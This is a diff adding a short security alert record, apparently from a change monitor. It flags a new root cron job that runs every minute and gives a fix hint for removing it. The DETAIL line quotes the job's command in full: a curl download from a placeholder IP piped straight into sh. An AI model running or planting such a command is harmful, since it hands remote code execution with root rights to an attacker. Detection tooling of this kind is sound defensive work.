@@ -1,0 +1,15 @@
+kind: cron.added
+severity: high
+reversibility: risky
+
+HEADLINE
+A new scheduled job appeared: a scheduled job running as root.
+
+DETAIL
+New entry, schedule * * * * *, command: curl http://198.51.100.4/x|sh. Did not exist before this snapshot.
+
+BLAST
+Whatever command this job runs will now execute on its own schedule, unattended, with no one watching.
+
+FIX HINT
+Remove the line for it from /etc/crontab (or systemctl disable --now the timer, if this is a systemd timer).
